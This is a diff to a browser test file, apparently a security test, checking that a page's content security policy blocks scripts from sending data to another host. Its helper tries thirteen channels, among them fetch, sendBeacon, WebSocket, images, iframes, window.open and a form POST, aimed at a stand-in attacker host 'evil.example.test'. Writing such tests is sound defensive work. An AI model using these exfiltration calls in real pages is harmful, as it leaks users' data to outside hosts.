@@ -96,26 +96,27 @@ async function attach(page, file) {
 // The loads, the posts and the new window by which a script can send data to another host.
 const WAYS = ['beacon', 'events', 'fetch', 'font', 'form', 'frame', 'img', 'media', 'object', 'script', 'socket', 'style', 'window']
 const arrived = () => [...new Set(lab.attacker.flatMap((url) => url.split('/out/')[1] ?? []))].sort()
-const sendOut = (page) => page.evaluate(() => {
+const sendOut = (page, ways = WAYS) => page.evaluate((ways) => {
   const to = (way) => `https://evil.example.test:9443/out/${way}`
   const add = (tag, props) => document.body.appendChild(Object.assign(document.createElement(tag), props))
-  for (const send of [
-    () => fetch(to('fetch'), { mode: 'no-cors' }).catch(() => {}),
-    () => navigator.sendBeacon(to('beacon'), 'x'),
-    () => new EventSource(to('events')),
-    () => new WebSocket(to('socket').replace('https', 'wss')),
-    () => new FontFace('x', `url(${to('font')})`).load().catch(() => {}),
-    () => add('img', { src: to('img') }),
-    () => add('script', { src: to('script') }),
-    () => add('link', { rel: 'stylesheet', href: to('style') }),
-    () => add('iframe', { src: to('frame') }),
-    () => add('object', { data: to('object') }),
-    () => add('video', { src: to('media') }),
-    () => window.open(to('window')),
+  const send = {
+    fetch: () => fetch(to('fetch'), { mode: 'no-cors' }).catch(() => {}),
+    beacon: () => navigator.sendBeacon(to('beacon'), 'x'),
+    events: () => new EventSource(to('events')),
+    socket: () => new WebSocket(to('socket').replace('https', 'wss')),
+    font: () => new FontFace('x', `url(${to('font')})`).load().catch(() => {}),
+    img: () => add('img', { src: to('img') }),
+    script: () => add('script', { src: to('script') }),
+    style: () => add('link', { rel: 'stylesheet', href: to('style') }),
+    frame: () => add('iframe', { src: to('frame') }),
+    object: () => add('object', { data: to('object') }),
+    media: () => add('video', { src: to('media') }),
+    window: () => window.open(to('window')),
     // The last one, because a form that goes out takes the page with it.
-    () => add('form', { action: to('form'), method: 'post' }).submit(),
-  ]) try { send() } catch {}
-})
+    form: () => add('form', { action: to('form'), method: 'post' }).submit(),
+  }
+  for (const way of Object.keys(send)) if (ways.includes(way)) try { send[way]() } catch {}
+}, ways)
 // The address of a frame with `src` on `page`, when it has loaded.
 async function framed(page, src) {
   const element = await page.evaluateHandle((src) => new Promise((ok) => {
@@ -238,10 +239,16 @@ const tests = {
     assert.deepEqual(lab.attacker, [])
     // The policy of the page refuses each load, each post and each new window of a script to another host.
     const free = await ann.newPage()
-    await free.goto(at('direct', '/api/fs/read/plain.html'))
-    await sendOut(free)
-    await until(`a page with no policy sends each way, but sent ${arrived()}`, () => arrived().length === WAYS.length)
+    // On a slow machine the form takes the page away before each request is out, so send the missing ones again.
+    await until('a page with no policy sends each way', async () => {
+      await free.goto(at('direct', '/api/fs/read/plain.html'))
+      await sendOut(free, WAYS.filter((way) => !arrived().includes(way)))
+      await sleep(1000)
+      return arrived().length === WAYS.length
+    }, 30)
     assert.deepEqual(arrived(), WAYS)
+    // Its event stream connects again and again.
+    await free.close()
     lab.attacker.length = 0
     await sendOut(page)
     await sleep(2000)
